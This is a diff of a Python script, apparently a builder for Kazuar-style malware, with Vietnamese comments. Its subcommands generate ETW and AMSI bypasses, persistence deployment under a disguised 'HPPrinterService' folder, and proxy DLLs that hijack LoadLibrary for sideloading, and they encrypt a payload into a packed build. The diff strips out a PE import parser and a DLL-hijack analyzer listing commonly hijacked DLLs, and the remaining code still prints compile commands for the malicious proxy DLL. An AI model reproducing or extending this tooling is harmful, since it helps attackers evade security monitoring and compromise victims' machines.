@@ -11,14 +11,12 @@ Encrypt/Decrypt: import tu kazuar_encrypt module (Huong B)
 Su dung:
   python kazuar_builder.py bypass -o output/         [--etw] [--amsi]
   python kazuar_builder.py deploy -o output/          --namespace C:\\ --folder MyDir
-  python kazuar_builder.py redirect -o output/        --dll version.dll [--target-exe app.exe]
-  python kazuar_builder.py build -i payload.bin -o packed.bin --seed "2337973361" --features bypass,deploy,redirect
-  python kazuar_builder.py hijack -i target.exe
+  python kazuar_builder.py redirect -o output/        --dll version.dll
+  python kazuar_builder.py build -i payload.bin -o output/ --seed "2337973361" --features bypass,deploy,redirect
 """
 
 import argparse
 import os
-import struct
 import sys
 
 try:
@@ -373,8 +371,7 @@ try {{
 # Re-implement: LoadLibraryControlFlowRedirection (DLL sideloading + hook)
 
 def generate_loadlibrary_redirect(output_dir: str,
-                                  dll_name: str = "version.dll",
-                                  target_exe: str = None) -> list[str]:
+                                  dll_name: str = "version.dll") -> list[str]:
     """Generate C source for DLL that redirects LoadLibrary control flow."""
     os.makedirs(output_dir, exist_ok=True)
     files = []
@@ -400,17 +397,6 @@ def generate_loadlibrary_redirect(output_dir: str,
             "SymFromAddr", "StackWalk64",
         ],
     }
-
-    # If target_exe provided, parse its imports to get real export list
-    if target_exe and os.path.isfile(target_exe):
-        try:
-            pe_info = analyze_pe_imports(target_exe)
-            for imp_dll, funcs in pe_info["import_details"].items():
-                if imp_dll.lower() == dll_name.lower() and funcs:
-                    export_map[dll_name.lower()] = funcs
-                    break
-        except Exception:
-            pass
 
     exports = export_map.get(dll_name.lower(), ["DummyExport"])
 
@@ -708,169 +694,7 @@ END
     print(f"      Proxy DLL: {dll_name} -> {dll_base}_orig.dll")
     print(f"      Exports forwarded: {len(exports)}")
     print(f"      Compile: cl /LD main.c core.c /Fe:{dll_name} /link target.obj dbghelp.lib")
-    if target_exe:
-        print(f"      Target EXE: {target_exe}")
     return files
-
-
-# ===== PE Import Analysis (for Feature 3) =====
-
-KNOWN_DLLS = {
-    "kernel32.dll", "kernelbase.dll", "ntdll.dll",
-    "advapi32.dll", "clbcatq.dll", "combase.dll",
-    "comdlg32.dll", "gdi32.dll", "gdiplus.dll",
-    "imm32.dll", "msctf.dll", "msvcrt.dll",
-    "ole32.dll", "oleaut32.dll", "rpcrt4.dll",
-    "sechost.dll", "setupapi.dll", "shell32.dll",
-    "shcore.dll", "shlwapi.dll", "user32.dll",
-    "ws2_32.dll",
-}
-
-COMMONLY_HIJACKED = {
-    "version.dll", "winmm.dll", "dbghelp.dll",
-    "dwmapi.dll", "cryptsp.dll", "cryptbase.dll",
-    "profapi.dll", "sspicli.dll", "wintrust.dll",
-    "userenv.dll", "mpr.dll", "msimg32.dll",
-}
-
-
-def analyze_pe_imports(filepath: str) -> dict:
-    """Minimal PE parser — extract import table."""
-    with open(filepath, "rb") as f:
-        data = f.read()
-
-    if data[:2] != b"MZ":
-        raise ValueError("Not a valid PE file")
-
-    pe_offset = struct.unpack_from("<I", data, 0x3C)[0]
-    if data[pe_offset:pe_offset+4] != b"PE\x00\x00":
-        raise ValueError("Missing PE signature")
-
-    machine = struct.unpack_from("<H", data, pe_offset + 4)[0]
-    is_64bit = machine == 0x8664
-    characteristics = struct.unpack_from("<H", data, pe_offset + 22)[0]
-    is_dll = bool(characteristics & 0x2000)
-
-    opt_offset = pe_offset + 24
-    opt_magic = struct.unpack_from("<H", data, opt_offset)[0]
-
-    if opt_magic == 0x20b:  # PE32+
-        import_rva = struct.unpack_from("<I", data, opt_offset + 120)[0]
-        num_rva = struct.unpack_from("<I", data, opt_offset + 108)[0]
-        sec_size = struct.unpack_from("<I", data, opt_offset + 148)[0] if num_rva > 4 else 0
-        sections_offset = opt_offset + 240
-    else:  # PE32
-        import_rva = struct.unpack_from("<I", data, opt_offset + 104)[0]
-        num_rva = struct.unpack_from("<I", data, opt_offset + 92)[0]
-        sec_size = struct.unpack_from("<I", data, opt_offset + 132)[0] if num_rva > 4 else 0
-        sections_offset = opt_offset + 224
-
-    num_sections = struct.unpack_from("<H", data, pe_offset + 6)[0]
-    sections = []
-    for i in range(num_sections):
-        s_off = sections_offset + i * 40
-        s_vaddr = struct.unpack_from("<I", data, s_off + 12)[0]
-        s_vsize = struct.unpack_from("<I", data, s_off + 8)[0]
-        s_rawptr = struct.unpack_from("<I", data, s_off + 20)[0]
-        sections.append((s_vaddr, s_vsize, s_rawptr))
-
-    def rva_to_offset(rva):
-        for s_vaddr, s_vsize, s_rawptr in sections:
-            if s_vaddr <= rva < s_vaddr + s_vsize:
-                return rva - s_vaddr + s_rawptr
-        return None
-
-    imports = []
-    import_details = {}
-    if import_rva > 0:
-        imp_offset = rva_to_offset(import_rva)
-        if imp_offset:
-            idx = 0
-            while True:
-                entry_off = imp_offset + idx * 20
-                if entry_off + 20 > len(data):
-                    break
-                name_rva = struct.unpack_from("<I", data, entry_off + 12)[0]
-                if name_rva == 0:
-                    break
-                name_offset = rva_to_offset(name_rva)
-                if name_offset and name_offset < len(data):
-                    end = data.index(b"\x00", name_offset)
-                    dll_n = data[name_offset:end].decode("ascii", errors="replace")
-                    imports.append(dll_n)
-
-                    ilt_rva = struct.unpack_from("<I", data, entry_off)[0]
-                    functions = []
-                    if ilt_rva > 0:
-                        ilt_off = rva_to_offset(ilt_rva)
-                        if ilt_off:
-                            f_idx = 0
-                            entry_size = 8 if is_64bit else 4
-                            while True:
-                                f_off = ilt_off + f_idx * entry_size
-                                if f_off + entry_size > len(data):
-                                    break
-                                thunk = struct.unpack_from(
-                                    "<Q" if is_64bit else "<I", data, f_off)[0]
-                                if thunk == 0:
-                                    break
-                                ordinal_flag = 1 << (63 if is_64bit else 31)
-                                if thunk & ordinal_flag:
-                                    functions.append(f"Ordinal_{thunk & 0xFFFF}")
-                                else:
-                                    hint_off = rva_to_offset(thunk & 0x7FFFFFFF)
-                                    if hint_off and hint_off + 2 < len(data):
-                                        try:
-                                            fname_end = data.index(b"\x00", hint_off + 2)
-                                            functions.append(data[hint_off+2:fname_end].decode(
-                                                "ascii", errors="replace"))
-                                        except (ValueError, UnicodeDecodeError):
-                                            pass
-                                f_idx += 1
-                    import_details[dll_n] = functions
-                idx += 1
-
-    return {
-        "filename": os.path.basename(filepath),
-        "is_exe": not is_dll,
-        "is_64bit": is_64bit,
-        "is_signed": sec_size > 0,
-        "imports": imports,
-        "import_details": import_details,
-    }
-
-
-def print_hijack_analysis(filepath: str):
-    pe_info = analyze_pe_imports(filepath)
-
-    print(f"\n  DLL HIJACK ANALYSIS: {pe_info['filename']}")
-    print(f"  {'='*50}")
-    print(f"  Type:    {'EXE' if pe_info['is_exe'] else 'DLL'}")
-    print(f"  Arch:    {'x64' if pe_info['is_64bit'] else 'x86'}")
-    print(f"  Signed:  {'Yes' if pe_info['is_signed'] else 'No'}")
-    print(f"  Imports: {len(pe_info['imports'])} DLLs")
-
-    high, medium = [], []
-    for dll_n in pe_info["imports"]:
-        dl = dll_n.lower()
-        funcs = pe_info["import_details"].get(dll_n, [])
-        if dl in KNOWN_DLLS:
-            continue
-        elif dl in COMMONLY_HIJACKED:
-            high.append((dll_n, len(funcs), "Thuong bi hijack"))
-        elif not dl.startswith("api-ms-"):
-            medium.append((dll_n, len(funcs), "Co the hijack"))
-
-    if high:
-        print(f"\n  --- HIGH RISK ---")
-        for name, cnt, note in high:
-            print(f"  [{name}] {cnt} functions — {note}")
-    if medium:
-        print(f"\n  --- MEDIUM RISK ---")
-        for name, cnt, note in medium:
-            print(f"  [{name}] {cnt} functions — {note}")
-
-    return pe_info
 
 
 # ===== Builder: combine features + encrypt =====
@@ -947,10 +771,7 @@ def main():
   python kazuar_builder.py redirect -o output/ --dll version.dll
 
   # Full build (encrypt + all features)
-  python kazuar_builder.py build -i payload.bin -o output/ --seed "2337973361" --features bypass,deploy,redirect
-
-  # DLL hijack analysis
-  python kazuar_builder.py hijack -i target.exe"""
+  python kazuar_builder.py build -i payload.bin -o output/ --seed "2337973361" --features bypass,deploy,redirect"""
     )
 
     sub = parser.add_subparsers(dest="command")
@@ -974,7 +795,6 @@ def main():
     rd = sub.add_parser("redirect", help="Generate LoadLibrary redirect DLL (POC 3)")
     rd.add_argument("-o", "--output", required=True, help="Output directory")
     rd.add_argument("--dll", default="version.dll", help="DLL name (default: version.dll)")
-    rd.add_argument("--target-exe", help="Target EXE to parse imports from")
 
     # build (all features + encrypt)
     bd = sub.add_parser("build", help="Full build: encrypt + features")
@@ -986,10 +806,6 @@ def main():
     bd.add_argument("--dll", default="version.dll")
     bd.add_argument("--namespace", default="C:\\")
     bd.add_argument("--folder", default="HPPrinterService")
-
-    # hijack
-    hj = sub.add_parser("hijack", help="Analyze PE for DLL hijack")
-    hj.add_argument("-i", "--input", required=True, help="PE file")
 
     args = parser.parse_args()
 
@@ -1007,7 +823,7 @@ def main():
                                    generate_ps1=not args.no_ps1)
 
     elif args.command == "redirect":
-        generate_loadlibrary_redirect(args.output, args.dll, args.target_exe)
+        generate_loadlibrary_redirect(args.output, args.dll)
 
     elif args.command == "build":
         features = [f.strip() for f in args.features.split(",")]
@@ -1015,8 +831,6 @@ def main():
                   dll_name=args.dll, namespace_path=args.namespace,
                   folder_name=args.folder)
 
-    elif args.command == "hijack":
-        print_hijack_analysis(args.input)
 
 
 if __name__ == "__main__":
